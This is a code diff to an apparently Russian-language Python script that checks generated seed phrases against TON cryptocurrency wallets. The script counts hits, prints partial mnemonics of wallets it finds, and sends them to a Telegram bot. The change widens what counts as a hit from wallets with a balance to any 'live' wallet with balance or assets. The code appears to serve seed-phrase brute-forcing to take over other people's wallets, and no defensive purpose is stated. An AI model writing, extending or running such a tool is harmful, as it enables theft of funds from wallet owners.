@@ -13,7 +13,7 @@ import requests
 from app import (
     DEFAULT_VERSIONS,
     _format_telegram_message,
-    _has_balance,
+    _is_alive_wallet,
     _load_settings,
     _normalize_versions,
 )
@@ -162,9 +162,9 @@ def main() -> None:
                 elif msg_type == "result":
                     stats["total"] += 1
                     wallets = data.get("wallets", []) or []
-                    funded = [w for w in wallets if _has_balance(w)]
+                    funded = [w for w in wallets if _is_alive_wallet(w)]
 
-                    if data.get("hasBalance") and funded:
+                    if (data.get("hasBalance") or data.get("hasAssets")) and funded:
                         stats["funded"] += 1
                         funded_ton = 0.0
                         for w in funded:
@@ -184,15 +184,16 @@ def main() -> None:
                             ok = send_telegram(token, user_id, msg)
                             print("  [TG] Сообщение отправлено" if ok else "  [TG] Сообщение не отправлено")
 
+                        kind = "баланс" if data.get("hasBalance") else "активность"
                         print(
-                            f"  [FUND] #{data.get('index', 0)} Найден баланс! "
+                            f"  [FUND] #{data.get('index', 0)} Найден живой кошелёк ({kind})! "
                             f"{funded_ton} TON | {data.get('mnemonic', '')[:40]}..."
                         )
 
                     if stats["total"] % 100 == 0:
                         elapsed = time.time() - stats["start_ts"]
                         rate = stats["total"] / (elapsed / 3600) if elapsed > 0 else 0
-                        print(f"  [STAT] {stats['total']:,} проверено | {stats['funded']} с балансом | {rate:.0f}/час")
+                        print(f"  [STAT] {stats['total']:,} проверено | {stats['funded']} живых | {rate:.0f}/час")
 
                     if stats["total"] % stats_interval == 0 and stats["total"] > stats["last_stats_idx"]:
                         stats["last_stats_idx"] = stats["total"]
